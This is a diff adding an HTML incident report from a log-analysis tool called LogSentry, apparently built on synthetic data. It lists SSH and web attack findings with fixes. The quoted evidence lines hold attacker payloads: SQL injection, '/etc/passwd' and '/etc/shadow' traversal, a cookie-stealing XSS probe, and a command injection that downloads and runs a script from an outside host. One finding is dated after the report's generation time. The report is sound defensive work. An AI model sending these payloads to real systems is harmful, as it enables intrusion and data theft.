@@ -1,0 +1,313 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>LogSentry report</title>
+<style>
+:root { color-scheme: dark; --bg:#0d1117; --panel:#161b22; --line:#30363d; --text:#e6edf3; --muted:#8b949e; --accent:#3fb950; }
+* { box-sizing: border-box; }
+body { margin:0; font:15px/1.55 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif; background:var(--bg); color:var(--text); }
+main { max-width:1100px; margin:0 auto; padding:32px 20px 60px; }
+h1 { margin:0; font-size:28px; letter-spacing:.5px; } h1 span { color:var(--accent); }
+h2 { margin:40px 0 12px; font-size:19px; border-bottom:1px solid var(--line); padding-bottom:6px; }
+h3 { margin:0; font-size:16px; flex:1; }
+.sub { color:var(--muted); margin:6px 0 0; }
+.verdict { margin-top:16px; }
+.cards { display:grid; grid-template-columns:repeat(5,1fr); gap:12px; margin-top:20px; }
+.card { background:var(--panel); border:1px solid var(--line); border-top:3px solid var(--c); border-radius:10px; padding:14px; text-transform:capitalize; color:var(--muted); }
+.card .n { font-size:28px; font-weight:700; color:var(--text); }
+.stats { display:flex; gap:24px; flex-wrap:wrap; color:var(--muted); margin-top:14px; } .stats b { color:var(--text); }
+table { width:100%; border-collapse:collapse; background:var(--panel); border:1px solid var(--line); border-radius:10px; overflow:hidden; font-size:14px; }
+th,td { text-align:left; padding:9px 12px; border-bottom:1px solid var(--line); } th { color:var(--muted); font-weight:600; }
+.badge { display:inline-block; padding:2px 9px; border-radius:999px; font-size:11px; font-weight:700; letter-spacing:.6px; color:#0d1117; background:var(--c); }
+.finding { background:var(--panel); border:1px solid var(--line); border-left:4px solid var(--c); border-radius:10px; padding:16px 18px; margin:14px 0; }
+.finding header { display:flex; align-items:center; gap:10px; }
+.rule { color:var(--muted); font-size:12px; }
+.meta { display:flex; flex-wrap:wrap; gap:6px 18px; color:var(--muted); font-size:13px; margin:10px 0 4px; } .meta b { color:var(--text); font-weight:600; }
+.fix { background:#0f2a1a; border:1px solid #1f6f3a; padding:8px 12px; border-radius:8px; }
+.details { color:var(--muted); font-size:13px; margin:8px 0; padding-left:18px; word-break:break-word; }
+details summary { cursor:pointer; color:var(--muted); font-size:13px; }
+pre { background:#0b0f14; border:1px solid var(--line); padding:8px 10px; border-radius:6px; overflow-x:auto; font-size:12px; white-space:pre-wrap; word-break:break-all; }
+code { font-family:ui-monospace,SFMono-Regular,Consolas,monospace; }
+.ok { color:var(--accent); }
+.note { color:var(--muted); font-size:13px; }
+@media (max-width:700px) { .cards { grid-template-columns:repeat(2,1fr); } }
+</style>
+</head>
+<body><main>
+<h1>Log<span>Sentry</span> report</h1>
+<p class="sub">Generated 2026-12-16 13:53 UTC &middot; LogSentry 0.1.0</p>
+<p class="verdict">Worst finding: <span class="badge" style="--c:#ff4d6d">CRITICAL</span></p>
+<div class="cards"><div class="card" style="--c:#ff4d6d"><div class="n">3</div><div>critical</div></div><div class="card" style="--c:#ff9f43"><div class="n">7</div><div>high</div></div><div class="card" style="--c:#feca57"><div class="n">7</div><div>medium</div></div><div class="card" style="--c:#54a0ff"><div class="n">1</div><div>low</div></div><div class="card" style="--c:#8395a7"><div class="n">0</div><div>info</div></div></div>
+<div class="stats"><span><b>346</b> SSH auth events</span><span><b>2116</b> HTTP requests</span><span><b>18</b> findings</span><span><b>8</b> offending addresses</span></div>
+
+<h2>Top offending addresses</h2>
+<table><thead><tr><th>Address</th><th>Worst</th><th>Risk score</th><th>Log events</th><th>Rules</th></tr></thead><tbody><tr><td><code>203.0.113.150</code></td><td><span class="badge" style="--c:#ff4d6d">CRITICAL</span></td><td>25</td><td>5</td><td>LS-WEB-001, LS-WEB-004, LS-WEB-005</td></tr><tr><td><code>203.0.113.45</code></td><td><span class="badge" style="--c:#ff4d6d">CRITICAL</span></td><td>22</td><td>257</td><td>LS-SSH-001, LS-SSH-002</td></tr><tr><td><code>203.0.113.99</code></td><td><span class="badge" style="--c:#ff4d6d">CRITICAL</span></td><td>18</td><td>40</td><td>LS-WEB-001, LS-WEB-002</td></tr><tr><td><code>192.0.2.77</code></td><td><span class="badge" style="--c:#ff9f43">HIGH</span></td><td>13</td><td>263</td><td>LS-WEB-001, LS-WEB-006, LS-WEB-007</td></tr><tr><td><code>198.51.100.23</code></td><td><span class="badge" style="--c:#ff9f43">HIGH</span></td><td>10</td><td>30</td><td>LS-SSH-001, LS-SSH-003</td></tr><tr><td><code>203.0.113.200</code></td><td><span class="badge" style="--c:#ff9f43">HIGH</span></td><td>7</td><td>520</td><td>LS-WEB-008</td></tr><tr><td><code>198.51.100.66</code></td><td><span class="badge" style="--c:#ff9f43">HIGH</span></td><td>7</td><td>65</td><td>LS-WEB-009</td></tr><tr><td><code>198.51.100.200</code></td><td><span class="badge" style="--c:#ff9f43">HIGH</span></td><td>7</td><td>4</td><td>LS-WEB-003</td></tr></tbody></table>
+
+<h2>Findings</h2>
+
+<article class="finding" style="--c:#ff4d6d">
+  <header><span class="badge" style="--c:#ff4d6d">CRITICAL</span><h3>Successful SSH login after repeated failures</h3><code class="rule">LS-SSH-002</code></header>
+  <div class="meta">
+    <span><b>Source</b> 203.0.113.45</span>
+    <span><b>Count</b> 226</span>
+    <span><b>First</b> 2026-12-15 10:22:04 UTC</span>
+    <span><b>Last</b> 2026-12-15 10:22:04 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1110 Brute Force -&gt; T1078 Valid Accounts</span>
+  </div>
+  <p>&#x27;ubuntu&#x27; logged in via password after 226 failed attempts from the same address. The password may have been guessed.</p>
+  <p class="fix"><b>Recommended action:</b> Confirm with the account owner. If not legitimate: treat the host as compromised, kill the session, rotate credentials and keys, review ~/.ssh/authorized_keys, cron jobs and new users.</p>
+  <ul class="details"><li><b>user:</b> ubuntu</li><li><b>method:</b> password</li></ul>
+  <details><summary>Evidence (1 sample line(s), secrets redacted)</summary><pre>Dec 15 10:22:04 web01 sshd[4266]: Accepted password for ubuntu from 203.0.113.45 port 53940 ssh2</pre></details>
+</article>
+<article class="finding" style="--c:#ff4d6d">
+  <header><span class="badge" style="--c:#ff4d6d">CRITICAL</span><h3>SQL injection attempts</h3><code class="rule">LS-WEB-002</code></header>
+  <div class="meta">
+    <span><b>Source</b> 203.0.113.99</span>
+    <span><b>Count</b> 40</span>
+    <span><b>First</b> 2026-12-15 19:00:00 UTC</span>
+    <span><b>Last</b> 2026-12-15 19:01:57 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1190 Exploit Public-Facing Application</span>
+  </div>
+  <p>40 request(s) matched SQL injection patterns. 5 of these got a 2xx response: check those by hand, the attack may have worked.</p>
+  <p class="fix"><b>Recommended action:</b> Use parameterised queries everywhere; put a WAF rule in front of the affected endpoints and check the database logs for the same time window.</p>
+  <ul class="details"><li><b>status_codes:</b> {&quot;200&quot;: 5, &quot;400&quot;: 27, &quot;500&quot;: 8}</li><li><b>successful_2xx:</b> 5</li></ul>
+  <details><summary>Evidence (3 sample line(s), secrets redacted)</summary><pre>203.0.113.99 - - [15/Dec/2026:19:00:00 +0000] &quot;GET /api/products?id=1%27%20AND%201%3D1--%20- HTTP/1.1&quot; 200 12185 &quot;-&quot; &quot;sqlmap/1.8.2#stable (https://sqlmap.org)&quot;</pre><pre>203.0.113.99 - - [15/Dec/2026:19:00:21 +0000] &quot;GET /api/products?id=1%27%20AND%20SLEEP(5)--%20- HTTP/1.1&quot; 200 10827 &quot;-&quot; &quot;sqlmap/1.8.2#stable (https://sqlmap.org)&quot;</pre><pre>203.0.113.99 - - [15/Dec/2026:19:00:42 +0000] &quot;GET /api/products?id=1%27%20UNION%20SELECT%20table_name,2,3%20FROM%20information_schema.tables--%20- HTTP/1.1&quot; 200 4846 &quot;-&quot; &quot;sqlmap/1.8.2#stable (https://sqlmap.org)&quot;</pre></details>
+</article>
+<article class="finding" style="--c:#ff4d6d">
+  <header><span class="badge" style="--c:#ff4d6d">CRITICAL</span><h3>Path traversal / local file inclusion</h3><code class="rule">LS-WEB-004</code></header>
+  <div class="meta">
+    <span><b>Source</b> 203.0.113.150</span>
+    <span><b>Count</b> 4</span>
+    <span><b>First</b> 2026-12-16 04:00:00 UTC</span>
+    <span><b>Last</b> 2026-12-16 04:00:15 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1083 File and Directory Discovery</span>
+  </div>
+  <p>4 request(s) matched path traversal / LFI patterns. 1 of these got a 2xx response: check those by hand, the attack may have worked.</p>
+  <p class="fix"><b>Recommended action:</b> Never build file paths from user input; resolve the path and check it stays inside the allowed directory. Verify that no 2xx response returned file contents.</p>
+  <ul class="details"><li><b>status_codes:</b> {&quot;200&quot;: 1, &quot;404&quot;: 3}</li><li><b>successful_2xx:</b> 1</li></ul>
+  <details><summary>Evidence (3 sample line(s), secrets redacted)</summary><pre>203.0.113.150 - - [16/Dec/2026:04:00:00 +0000] &quot;GET /download?file=../../../../etc/passwd HTTP/1.1&quot; 200 11972 &quot;-&quot; &quot;Mozilla/5.0 zgrab/0.x&quot;</pre><pre>203.0.113.150 - - [16/Dec/2026:04:00:05 +0000] &quot;GET /index.php?page=php://filter/convert.base64-encode/resource=index HTTP/1.1&quot; 404 162 &quot;-&quot; &quot;Mozilla/5.0 zgrab/0.x&quot;</pre><pre>203.0.113.150 - - [16/Dec/2026:04:00:10 +0000] &quot;GET /static/..%2f..%2f..%2fetc%2fshadow HTTP/1.1&quot; 404 162 &quot;-&quot; &quot;Mozilla/5.0 zgrab/0.x&quot;</pre></details>
+</article>
+<article class="finding" style="--c:#ff9f43">
+  <header><span class="badge" style="--c:#ff9f43">HIGH</span><h3>Request flood from a single address</h3><code class="rule">LS-WEB-008</code></header>
+  <div class="meta">
+    <span><b>Source</b> 203.0.113.200</span>
+    <span><b>Count</b> 520</span>
+    <span><b>First</b> 2026-12-17 02:00:00 UTC</span>
+    <span><b>Last</b> 2026-12-17 02:00:51 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1498 Network Denial of Service / T1499 Endpoint DoS</span>
+  </div>
+  <p>520 requests within 60s from one address.</p>
+  <p class="fix"><b>Recommended action:</b> Add per-IP rate limiting (nginx limit_req) and, if it continues, block at the firewall or CDN.</p>
+  
+  <details><summary>Evidence (3 sample line(s), secrets redacted)</summary><pre>203.0.113.200 - - [17/Dec/2026:02:00:00 +0000] &quot;GET / HTTP/1.1&quot; 200 15970 &quot;-&quot; &quot;python-requests/2.32.3&quot;</pre><pre>203.0.113.200 - - [17/Dec/2026:02:00:00 +0000] &quot;GET / HTTP/1.1&quot; 200 23170 &quot;-&quot; &quot;python-requests/2.32.3&quot;</pre><pre>203.0.113.200 - - [17/Dec/2026:02:00:00 +0000] &quot;GET / HTTP/1.1&quot; 200 17886 &quot;-&quot; &quot;python-requests/2.32.3&quot;</pre></details>
+</article>
+<article class="finding" style="--c:#ff9f43">
+  <header><span class="badge" style="--c:#ff9f43">HIGH</span><h3>SSH brute force</h3><code class="rule">LS-SSH-001</code></header>
+  <div class="meta">
+    <span><b>Source</b> 203.0.113.45</span>
+    <span><b>Count</b> 226</span>
+    <span><b>First</b> 2026-12-15 10:13:00 UTC</span>
+    <span><b>Last</b> 2026-12-15 10:22:00 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1110 Brute Force</span>
+  </div>
+  <p>226 failed SSH logins from this address against 4 account(s).</p>
+  <p class="fix"><b>Recommended action:</b> Block the address (fail2ban sshd jail or firewall), disable password authentication (PasswordAuthentication no) and use SSH keys.</p>
+  <ul class="details"><li><b>targeted_users:</b> admin, root, test, ubuntu</li></ul>
+  <details><summary>Evidence (3 sample line(s), secrets redacted)</summary><pre>Dec 15 10:13:00 web01 sshd[4010]: Failed password for root from 203.0.113.45 port 51901 ssh2</pre><pre>Dec 15 10:13:02 web01 sshd[4011]: Failed password for root from 203.0.113.45 port 58756 ssh2</pre><pre>Dec 15 10:13:04 web01 sshd[4012]: Failed password for root from 203.0.113.45 port 53133 ssh2</pre></details>
+</article>
+<article class="finding" style="--c:#ff9f43">
+  <header><span class="badge" style="--c:#ff9f43">HIGH</span><h3>Login brute force over HTTP</h3><code class="rule">LS-WEB-009</code></header>
+  <div class="meta">
+    <span><b>Source</b> 198.51.100.66</span>
+    <span><b>Count</b> 65</span>
+    <span><b>First</b> 2026-12-14 11:00:00 UTC</span>
+    <span><b>Last</b> 2026-12-14 11:02:08 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1110 Brute Force</span>
+  </div>
+  <p>65 POST requests to login endpoints. Status codes alone cannot prove a successful login: check the application log for this address.</p>
+  <p class="fix"><b>Recommended action:</b> Add rate limiting and account lockout or CAPTCHA on the login form, enable MFA, and block the address.</p>
+  <ul class="details"><li><b>endpoints:</b> /wp-login.php</li><li><b>status_codes:</b> {&quot;200&quot;: 65}</li></ul>
+  <details><summary>Evidence (3 sample line(s), secrets redacted)</summary><pre>198.51.100.66 - - [14/Dec/2026:11:00:00 +0000] &quot;POST /wp-login.php HTTP/1.1&quot; 200 23618 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 6.1; rv:60.0) Gecko/20100101 Firefox/60.0&quot;</pre><pre>198.51.100.66 - - [14/Dec/2026:11:00:02 +0000] &quot;POST /wp-login.php HTTP/1.1&quot; 200 21729 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 6.1; rv:60.0) Gecko/20100101 Firefox/60.0&quot;</pre><pre>198.51.100.66 - - [14/Dec/2026:11:00:04 +0000] &quot;POST /wp-login.php HTTP/1.1&quot; 200 4835 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 6.1; rv:60.0) Gecko/20100101 Firefox/60.0&quot;</pre></details>
+</article>
+<article class="finding" style="--c:#ff9f43">
+  <header><span class="badge" style="--c:#ff9f43">HIGH</span><h3>SSH brute force</h3><code class="rule">LS-SSH-001</code></header>
+  <div class="meta">
+    <span><b>Source</b> 198.51.100.23</span>
+    <span><b>Count</b> 15</span>
+    <span><b>First</b> 2026-12-14 22:00:01 UTC</span>
+    <span><b>Last</b> 2026-12-14 22:00:43 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1110 Brute Force</span>
+  </div>
+  <p>15 failed SSH logins from this address against 15 account(s).</p>
+  <p class="fix"><b>Recommended action:</b> Block the address (fail2ban sshd jail or firewall), disable password authentication (PasswordAuthentication no) and use SSH keys.</p>
+  <ul class="details"><li><b>targeted_users:</b> admin, deploy1, dev, ftpuser, git, guest, jenkins, mysql, oracle, pi, postgres, support, test, ubuntu, user</li></ul>
+  <details><summary>Evidence (3 sample line(s), secrets redacted)</summary><pre>Dec 14 22:00:01 web01 sshd[4268]: Failed password for invalid user admin from 198.51.100.23 port 39063 ssh2</pre><pre>Dec 14 22:00:04 web01 sshd[4270]: Failed password for invalid user test from 198.51.100.23 port 55329 ssh2</pre><pre>Dec 14 22:00:07 web01 sshd[4272]: Failed password for invalid user oracle from 198.51.100.23 port 53687 ssh2</pre></details>
+</article>
+<article class="finding" style="--c:#ff9f43">
+  <header><span class="badge" style="--c:#ff9f43">HIGH</span><h3>Cross-site scripting (XSS) attempts</h3><code class="rule">LS-WEB-003</code></header>
+  <div class="meta">
+    <span><b>Source</b> 198.51.100.200</span>
+    <span><b>Count</b> 4</span>
+    <span><b>First</b> 2026-12-16 18:00:00 UTC</span>
+    <span><b>Last</b> 2026-12-16 18:00:27 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1189 Drive-by Compromise</span>
+  </div>
+  <p>4 request(s) matched XSS patterns. 4 of these got a 2xx response: check those by hand, the attack may have worked.</p>
+  <p class="fix"><b>Recommended action:</b> Encode output by context and send a Content-Security-Policy header. Check whether any of these payloads are stored and shown to other users.</p>
+  <ul class="details"><li><b>status_codes:</b> {&quot;200&quot;: 4}</li><li><b>successful_2xx:</b> 4</li></ul>
+  <details><summary>Evidence (3 sample line(s), secrets redacted)</summary><pre>198.51.100.200 - - [16/Dec/2026:18:00:00 +0000] &quot;GET /search?q=%3Cscript%3Ealert(1)%3C/script%3E HTTP/1.1&quot; 200 13345 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36&quot;</pre><pre>198.51.100.200 - - [16/Dec/2026:18:00:09 +0000] &quot;GET /search?q=%22%3E%3Csvg/onload%3Dalert(document.cookie)%3E HTTP/1.1&quot; 200 2387 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537…</pre><pre>198.51.100.200 - - [16/Dec/2026:18:00:18 +0000] &quot;GET /search?q=javascript:alert(1) HTTP/1.1&quot; 200 2804 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36&quot;</pre></details>
+</article>
+<article class="finding" style="--c:#ff9f43">
+  <header><span class="badge" style="--c:#ff9f43">HIGH</span><h3>Probing for sensitive files</h3><code class="rule">LS-WEB-006</code></header>
+  <div class="meta">
+    <span><b>Source</b> 192.0.2.77</span>
+    <span><b>Count</b> 3</span>
+    <span><b>First</b> 2026-12-15 00:03:50 UTC</span>
+    <span><b>Last</b> 2026-12-15 00:03:52 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1083 File and Directory Discovery</span>
+  </div>
+  <p>3 request(s) matched sensitive-file probing patterns. 2 of these got a 2xx response: check those by hand, the attack may have worked.</p>
+  <p class="fix"><b>Recommended action:</b> Make sure none of these paths exist in the web root. Any 2xx response here is worth checking by hand: it may mean secrets were downloaded.</p>
+  <ul class="details"><li><b>status_codes:</b> {&quot;200&quot;: 2, &quot;403&quot;: 1}</li><li><b>successful_2xx:</b> 2</li></ul>
+  <details><summary>Evidence (3 sample line(s), secrets redacted)</summary><pre>192.0.2.77 - - [15/Dec/2026:00:03:50 +0000] &quot;GET /.env HTTP/1.1&quot; 200 612 &quot;-&quot; &quot;Fuzz Faster U Fool v2.1.0-dev&quot;</pre><pre>192.0.2.77 - - [15/Dec/2026:00:03:52 +0000] &quot;GET /backup.sql.gz HTTP/1.1&quot; 200 884213 &quot;-&quot; &quot;Fuzz Faster U Fool v2.1.0-dev&quot;</pre><pre>192.0.2.77 - - [15/Dec/2026:00:03:51 +0000] &quot;GET /.git/config HTTP/1.1&quot; 403 162 &quot;-&quot; &quot;Fuzz Faster U Fool v2.1.0-dev&quot;</pre></details>
+</article>
+<article class="finding" style="--c:#ff9f43">
+  <header><span class="badge" style="--c:#ff9f43">HIGH</span><h3>Command injection attempts</h3><code class="rule">LS-WEB-005</code></header>
+  <div class="meta">
+    <span><b>Source</b> 203.0.113.150</span>
+    <span><b>Count</b> 2</span>
+    <span><b>First</b> 2026-12-16 04:00:15 UTC</span>
+    <span><b>Last</b> 2026-12-16 04:00:20 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1059 Command and Scripting Interpreter</span>
+  </div>
+  <p>2 request(s) matched command injection patterns.</p>
+  <p class="fix"><b>Recommended action:</b> Never pass request data to a shell. Use argument lists (no shell=True) and allow-lists.</p>
+  <ul class="details"><li><b>status_codes:</b> {&quot;404&quot;: 2}</li><li><b>successful_2xx:</b> 0</li></ul>
+  <details><summary>Evidence (2 sample line(s), secrets redacted)</summary><pre>203.0.113.150 - - [16/Dec/2026:04:00:15 +0000] &quot;GET /cgi-bin/ping?host=127.0.0.1;cat%20/etc/passwd HTTP/1.1&quot; 404 162 &quot;-&quot; &quot;Mozilla/5.0 zgrab/0.x&quot;</pre><pre>203.0.113.150 - - [16/Dec/2026:04:00:20 +0000] &quot;GET /api/tools?cmd=$(curl%20http://203.0.113.250/x.sh|sh) HTTP/1.1&quot; 404 162 &quot;-&quot; &quot;Mozilla/5.0 zgrab/0.x&quot;</pre></details>
+</article>
+<article class="finding" style="--c:#feca57">
+  <header><span class="badge" style="--c:#feca57">MEDIUM</span><h3>Security scanner detected (ffuf)</h3><code class="rule">LS-WEB-001</code></header>
+  <div class="meta">
+    <span><b>Source</b> 192.0.2.77</span>
+    <span><b>Count</b> 263</span>
+    <span><b>First</b> 2026-12-15 00:02:00 UTC</span>
+    <span><b>Last</b> 2026-12-15 00:03:52 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1595 Active Scanning</span>
+  </div>
+  <p>263 request(s) with a ffuf User-Agent. Unless this was your own authorised test, someone is mapping the site for weaknesses.</p>
+  <p class="fix"><b>Recommended action:</b> Confirm it was not an authorised scan. Block the address, and review what the scanner was able to reach (2xx responses).</p>
+  <ul class="details"><li><b>tool:</b> ffuf</li><li><b>status_codes:</b> {&quot;200&quot;: 2, &quot;403&quot;: 1, &quot;404&quot;: 260}</li></ul>
+  <details><summary>Evidence (3 sample line(s), secrets redacted)</summary><pre>192.0.2.77 - - [15/Dec/2026:00:02:00 +0000] &quot;GET /uploads122 HTTP/1.1&quot; 404 162 &quot;-&quot; &quot;Fuzz Faster U Fool v2.1.0-dev&quot;</pre><pre>192.0.2.77 - - [15/Dec/2026:00:02:00 +0000] &quot;GET /cgi-bin144 HTTP/1.1&quot; 404 162 &quot;-&quot; &quot;Fuzz Faster U Fool v2.1.0-dev&quot;</pre><pre>192.0.2.77 - - [15/Dec/2026:00:02:00 +0000] &quot;GET /private183 HTTP/1.1&quot; 404 162 &quot;-&quot; &quot;Fuzz Faster U Fool v2.1.0-dev&quot;</pre></details>
+</article>
+<article class="finding" style="--c:#feca57">
+  <header><span class="badge" style="--c:#feca57">MEDIUM</span><h3>Content discovery (burst of 4xx errors)</h3><code class="rule">LS-WEB-007</code></header>
+  <div class="meta">
+    <span><b>Source</b> 192.0.2.77</span>
+    <span><b>Count</b> 261</span>
+    <span><b>First</b> 2026-12-15 00:02:00 UTC</span>
+    <span><b>Last</b> 2026-12-15 00:03:51 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1595.003 Wordlist Scanning</span>
+  </div>
+  <p>261 error responses within 300s: typical of directory brute forcing (ffuf, gobuster, dirb).</p>
+  <p class="fix"><b>Recommended action:</b> Rate-limit or block the address (fail2ban nginx-botsearch). Check which paths returned 2xx during the same period.</p>
+  <ul class="details"><li><b>distinct_paths:</b> 253</li></ul>
+  <details><summary>Evidence (3 sample line(s), secrets redacted)</summary><pre>192.0.2.77 - - [15/Dec/2026:00:02:00 +0000] &quot;GET /uploads122 HTTP/1.1&quot; 404 162 &quot;-&quot; &quot;Fuzz Faster U Fool v2.1.0-dev&quot;</pre><pre>192.0.2.77 - - [15/Dec/2026:00:02:00 +0000] &quot;GET /cgi-bin144 HTTP/1.1&quot; 404 162 &quot;-&quot; &quot;Fuzz Faster U Fool v2.1.0-dev&quot;</pre><pre>192.0.2.77 - - [15/Dec/2026:00:02:00 +0000] &quot;GET /private183 HTTP/1.1&quot; 404 162 &quot;-&quot; &quot;Fuzz Faster U Fool v2.1.0-dev&quot;</pre></details>
+</article>
+<article class="finding" style="--c:#feca57">
+  <header><span class="badge" style="--c:#feca57">MEDIUM</span><h3>Security scanner detected (sqlmap)</h3><code class="rule">LS-WEB-001</code></header>
+  <div class="meta">
+    <span><b>Source</b> 203.0.113.99</span>
+    <span><b>Count</b> 40</span>
+    <span><b>First</b> 2026-12-15 19:00:00 UTC</span>
+    <span><b>Last</b> 2026-12-15 19:01:57 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1595 Active Scanning</span>
+  </div>
+  <p>40 request(s) with a sqlmap User-Agent. Unless this was your own authorised test, someone is mapping the site for weaknesses.</p>
+  <p class="fix"><b>Recommended action:</b> Confirm it was not an authorised scan. Block the address, and review what the scanner was able to reach (2xx responses).</p>
+  <ul class="details"><li><b>tool:</b> sqlmap</li><li><b>status_codes:</b> {&quot;200&quot;: 5, &quot;400&quot;: 27, &quot;500&quot;: 8}</li></ul>
+  <details><summary>Evidence (3 sample line(s), secrets redacted)</summary><pre>203.0.113.99 - - [15/Dec/2026:19:00:00 +0000] &quot;GET /api/products?id=1%27%20AND%201%3D1--%20- HTTP/1.1&quot; 200 12185 &quot;-&quot; &quot;sqlmap/1.8.2#stable (https://sqlmap.org)&quot;</pre><pre>203.0.113.99 - - [15/Dec/2026:19:00:03 +0000] &quot;GET /api/products?id=1%20UNION%20ALL%20SELECT%20NULL,NULL,NULL--%20- HTTP/1.1&quot; 400 162 &quot;-&quot; &quot;sqlmap/1.8.2#stable (https://sqlmap.org)&quot;</pre><pre>203.0.113.99 - - [15/Dec/2026:19:00:06 +0000] &quot;GET /api/products?id=1%27%20AND%20SLEEP(5)--%20- HTTP/1.1&quot; 400 162 &quot;-&quot; &quot;sqlmap/1.8.2#stable (https://sqlmap.org)&quot;</pre></details>
+</article>
+<article class="finding" style="--c:#feca57">
+  <header><span class="badge" style="--c:#feca57">MEDIUM</span><h3>SSH username enumeration</h3><code class="rule">LS-SSH-003</code></header>
+  <div class="meta">
+    <span><b>Source</b> 198.51.100.23</span>
+    <span><b>Count</b> 15</span>
+    <span><b>First</b> 2026-12-14 22:00:00 UTC</span>
+    <span><b>Last</b> 2026-12-14 22:00:43 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1087 Account Discovery</span>
+  </div>
+  <p>Tried 15 usernames that do not exist on this host.</p>
+  <p class="fix"><b>Recommended action:</b> Expected background noise on internet-facing SSH. Restrict SSH with AllowUsers/AllowGroups and, if possible, a firewall allow-list or VPN.</p>
+  <ul class="details"><li><b>usernames:</b> admin, deploy1, dev, ftpuser, git, guest, jenkins, mysql, oracle, pi, postgres, support, test, ubuntu, user</li></ul>
+  <details><summary>Evidence (3 sample line(s), secrets redacted)</summary><pre>Dec 14 22:00:00 web01 sshd[4267]: Invalid user admin from 198.51.100.23 port 39063</pre><pre>Dec 14 22:00:01 web01 sshd[4268]: Failed password for invalid user admin from 198.51.100.23 port 39063 ssh2</pre><pre>Dec 14 22:00:03 web01 sshd[4269]: Invalid user test from 198.51.100.23 port 55329</pre></details>
+</article>
+<article class="finding" style="--c:#feca57">
+  <header><span class="badge" style="--c:#feca57">MEDIUM</span><h3>Distributed attack on account &#x27;admin&#x27;</h3><code class="rule">LS-SSH-004</code></header>
+  <div class="meta">
+    <span><b>Source</b> multiple addresses</span>
+    <span><b>Count</b> 10</span>
+    <span><b>First</b> 2026-12-14 22:00:01 UTC</span>
+    <span><b>Last</b> 2026-12-16 09:51:01 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1110.003 Password Spraying</span>
+  </div>
+  <p>40 failed logins for &#x27;admin&#x27; from 10 different addresses. Per-IP blocking alone will not stop this.</p>
+  <p class="fix"><b>Recommended action:</b> Disable password authentication for SSH, or protect the account with MFA. If the account is unused, remove or lock it.</p>
+  <ul class="details"><li><b>source_ips:</b> 198.51.100.100, 198.51.100.101, 198.51.100.102, 198.51.100.103, 198.51.100.104, 198.51.100.105, 198.51.100.106, 198.51.100.107, 198.51.100.23, 203.0.113.45</li></ul>
+  <details><summary>Evidence (3 sample line(s), secrets redacted)</summary><pre>Dec 14 22:00:01 web01 sshd[4268]: Failed password for invalid user admin from 198.51.100.23 port 39063 ssh2</pre><pre>Dec 15 10:19:01 web01 sshd[4191]: Failed password for invalid user admin from 203.0.113.45 port 42987 ssh2</pre><pre>Dec 15 10:19:03 web01 sshd[4193]: Failed password for invalid user admin from 203.0.113.45 port 42290 ssh2</pre></details>
+</article>
+<article class="finding" style="--c:#feca57">
+  <header><span class="badge" style="--c:#feca57">MEDIUM</span><h3>Security scanner detected (zgrab)</h3><code class="rule">LS-WEB-001</code></header>
+  <div class="meta">
+    <span><b>Source</b> 203.0.113.150</span>
+    <span><b>Count</b> 5</span>
+    <span><b>First</b> 2026-12-16 04:00:00 UTC</span>
+    <span><b>Last</b> 2026-12-16 04:00:20 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1595 Active Scanning</span>
+  </div>
+  <p>5 request(s) with a zgrab User-Agent. Unless this was your own authorised test, someone is mapping the site for weaknesses.</p>
+  <p class="fix"><b>Recommended action:</b> Confirm it was not an authorised scan. Block the address, and review what the scanner was able to reach (2xx responses).</p>
+  <ul class="details"><li><b>tool:</b> zgrab</li><li><b>status_codes:</b> {&quot;200&quot;: 1, &quot;404&quot;: 4}</li></ul>
+  <details><summary>Evidence (3 sample line(s), secrets redacted)</summary><pre>203.0.113.150 - - [16/Dec/2026:04:00:00 +0000] &quot;GET /download?file=../../../../etc/passwd HTTP/1.1&quot; 200 11972 &quot;-&quot; &quot;Mozilla/5.0 zgrab/0.x&quot;</pre><pre>203.0.113.150 - - [16/Dec/2026:04:00:05 +0000] &quot;GET /index.php?page=php://filter/convert.base64-encode/resource=index HTTP/1.1&quot; 404 162 &quot;-&quot; &quot;Mozilla/5.0 zgrab/0.x&quot;</pre><pre>203.0.113.150 - - [16/Dec/2026:04:00:10 +0000] &quot;GET /static/..%2f..%2f..%2fetc%2fshadow HTTP/1.1&quot; 404 162 &quot;-&quot; &quot;Mozilla/5.0 zgrab/0.x&quot;</pre></details>
+</article>
+<article class="finding" style="--c:#feca57">
+  <header><span class="badge" style="--c:#feca57">MEDIUM</span><h3>Direct root login over SSH</h3><code class="rule">LS-SSH-005</code></header>
+  <div class="meta">
+    <span><b>Source</b> multiple addresses</span>
+    <span><b>Count</b> 1</span>
+    <span><b>First</b> 2026-12-16 12:00:00 UTC</span>
+    <span><b>Last</b> 2026-12-16 12:00:00 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1078.003 Local Accounts</span>
+  </div>
+  <p>root logged in directly 1 time(s) from 1 address(es).</p>
